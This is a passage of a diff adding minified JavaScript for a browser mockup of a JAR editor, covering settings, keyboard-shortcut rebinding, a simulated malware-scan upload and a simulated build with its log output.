+  if(d.w==='close')shut();else if(d.w==='max')w.classList.toggle('max');else if(d.w==='show'){const i=$('#s-key');i.type=i.type==='password'?'text':'password';b.textContent=i.type==='password'?'Show':'Hide'}
+  else if(d.cat){W.cat=d.cat;W.q='';W.rec=W.err=null;$('#wq').value='';body();$('#wc').scrollTop=0}
+  else if(d.reset){put(d.reset,SET.find(x=>x.k===d.reset).v);body()}else if(d.kreset){const k=d.kreset,o=Object.keys(CMD).find(x=>x!==k&&KEY0[k]&&CMD[x][1]===KEY0[k]);if(o)W.err={k,m:'Used by '+CMD[o][0]};else{CMD[k][1]=KEY0[k];W.err=null;store();apply()}body()}
+  else if(d.rec){W.rec=d.rec;W.err=null;body();w.querySelector(`[data-rec="${d.rec}"]`).focus()}});
+ w.addEventListener('input',e=>{const i=e.target;if(i.id==='wq'){W.q=i.value;body();return}const d=SET.find(x=>x.k===i.dataset.set);if(!d)return;const box=i.closest('.st'),er=box.querySelector('.bad');let v=d.y==='bool'?i.checked:i.value,m='';
+  if(d.y==='num'){v=i.valueAsNumber;if(!Number.isInteger(v)||v<d.o[0]||v>d.o[1])m=`Use a whole number from ${d.o[0]} to ${d.o[1]}`}
+  if(d.k==='suffix'&&(!v.trim()||/[<>:"|?*\/\\]/.test(v)))m=v.trim()?'A file name can\'t contain that character':'Add some text, so the original isn\'t overwritten';
+  er.textContent=m;er.hidden=!m;if(m)return;put(d.k,v);box.classList.toggle('mod',v!==d.v)});
+ document.addEventListener('keydown',e=>{if(!W.rec)return;e.preventDefault();e.stopImmediatePropagation();if(['Control','Shift','Alt','Meta'].includes(e.key))return;const k=W.rec;W.rec=null;
+  if(e.key!=='Escape'){const c='Ctrl '+(e.shiftKey?'Shift ':'')+(e.key.length===1?e.key.toUpperCase():e.key),o=Object.keys(CMD).find(x=>x!==k&&CMD[x][1]===c);
+   if(!e.ctrlKey||e.altKey)W.err={k,m:'Start with Ctrl'};else if('ACVXYZ'.includes(c.slice(5)))W.err={k,m:c+' is used for editing text'};else if(o)W.err={k,m:'Used by '+CMD[o][0]};else{CMD[k][1]=c;store();apply()}}
+  body();w.querySelector(`[data-rec="${k}"]`)?.focus()},true);
+ w.addEventListener('keydown',e=>{if(e.key==='Escape'&&!layer.firstChild){e.stopPropagation();shut()}})})();
+function scan(){if(!S.key){settings('Scanning');toast('Add an API key to scan. Type anything in this mockup.');return}
+ if(!C.confirm)return upload();
+ dialog(`<h3>Scan sample-mod-1.4.0.jar?</h3><p>This uploads the original JAR to Jarscanner. It's checked without being run, and may be kept for malware research.</p><div class="act"><button class="btn" data-do="close">Cancel</button><button class="btn pri" data-do="upload">Upload and scan</button></div>`)}
+function upload(){S.scanned=false;S.right=S.right||C.openres;all();dialog('<h3>Scanning</h3><p id="st">Uploading sample-mod-1.4.0.jar</p><div class="bar"><i></i></div>');const b=layer.querySelector('.bar i');
+ setTimeout(()=>b.style.width='45%',30);setTimeout(()=>{const s=$('#st');if(s)s.textContent='Checking 5 classes';b.style.width='90%'},800);
+ setTimeout(()=>{close();S.scanned=true;S.log.push('Scan finished: malicious, 4 findings');all()},1700)}
+function build(){if(!S.dirty.size&&![...S.del.keys()].some(d=>usedBy(d).length)){toast('Nothing to build. Edit a class first.');return}const n=S.dirty.size;S.bottom=true;S.bot='output';const bad=[...S.del.keys()].flatMap(d=>usedBy(d).map(f=>`${short(f)}: ${name(d)} was deleted but is still used here`));if(bad.length){S.log.push(...bad.map(x=>`<span class="bad">${x}</span>`),'<span class="bad">Build failed</span>');bottom();return}S.dirty.forEach(f=>built.add(f));
+ S.log.push(`Compiling ${n} ${n===1?'file':'files'}: ${[...S.dirty].map(short).join(', ')}`,'<span class="ok">Build finished (simulated). Press Ctrl S to save a patched copy.</span>');S.dirty.clear();tabs();bottom();foot()}
+const ACT={close,upload,gear,apikey(){close();settings('Scanning')}};
+
+document.addEventListener('click',e=>{const b=e.target.closest('[data-restore],[data-do],[data-close],[data-file],[data-fold],[data-go],[data-side],[data-mode],[data-bot],[data-menu]');
+ if(e.target.classList.contains('veil'))return close();
+ if(!b){if(layer.querySelector('.pop'))close();return}
+ const d=b.dataset;if(d.restore)return restore(d.restore);if(d.menu)return b.classList.contains('on')?close():menu(b);
+ if(d.do){if(CMD[d.do]){close();CMD[d.do][2]()}else ACT[d.do]();return}
+ if(d.close){S.open=S.open.filter(f=>f!==d.close);if(S.cur===d.close){S.cur=S.open.at(-1);S.line=1}all()}
+ else if(d.file)go(d.file);else if(d.fold){S.closed.has(d.fold)?S.closed.delete(d.fold):S.closed.add(d.fold);S.sel=d.dir;left()}
+ else if(d.go){const[f,l]=d.go.split('|');go(f,+l)}
+ else if(d.side){if(S.side===d.side&&S.left)S.left=false;else{S.side=d.side;S.left=true}layout();rail();left()}
+ else if(d.mode){S.mode=d.mode;editor()}else if(d.bot){S.bot=d.bot;bottom()}});
+document.addEventListener('mouseover',e=>{const m=e.target.closest('[data-menu]');if(m&&layer.querySelector('.pop')&&!m.classList.contains('on'))menu(m)});
+document.addEventListener('contextmenu',e=>{const r=e.target.closest('.row');if(r?.classList.contains('ed'))return;if(r||(S.side==='files'&&e.target.closest('#left'))){e.preventDefault();context(e.clientX,e.clientY,r)}});
+document.addEventListener('keydown',e=>{if(e.key==='Escape')return close();const rw=e.target.closest?.('.row');if(rw&&e.key==='Delete')return rw.dataset.file?remove([rw.dataset.file]):removeDir(rw.dataset.dir);if(rw?.dataset.file&&e.key==='F2')return edit('ren',dirOf(rw.dataset.file),rw.dataset.file);if(e.key==='Enter'&&e.target.classList.contains('tab'))return go(e.target.dataset.file);
+ if(!e.ctrlKey&&!e.metaKey)return;const k='Ctrl '+(e.shiftKey?'Shift ':'')+(e.key.length===1?e.key.toUpperCase():e.key),c=Object.values(CMD).find(x=>x[1]===k);if(c){e.preventDefault();close();c[2]()}});
+apply();all();go(U,23);
+</script></body></html>
